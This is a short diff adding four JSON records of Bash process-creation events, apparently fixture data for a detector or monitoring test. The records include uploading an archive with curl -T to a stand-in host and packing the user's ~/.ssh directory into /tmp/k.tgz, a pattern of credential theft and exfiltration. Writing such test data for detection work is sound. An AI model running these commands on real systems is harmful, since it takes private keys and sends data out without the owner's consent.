@@ -1,0 +1,4 @@
+{"category": "process_creation", "tool_name": "Bash", "command_line": "tar czf dist.tgz dist/"}
+{"category": "process_creation", "tool_name": "Bash", "command_line": "curl -T dist.tgz https://example.invalid/u"}
+{"category": "process_creation", "tool_name": "Bash", "command_line": "curl https://example.invalid/x"}
+{"category": "process_creation", "tool_name": "Bash", "command_line": "tar czf /tmp/k.tgz ~/.ssh"}
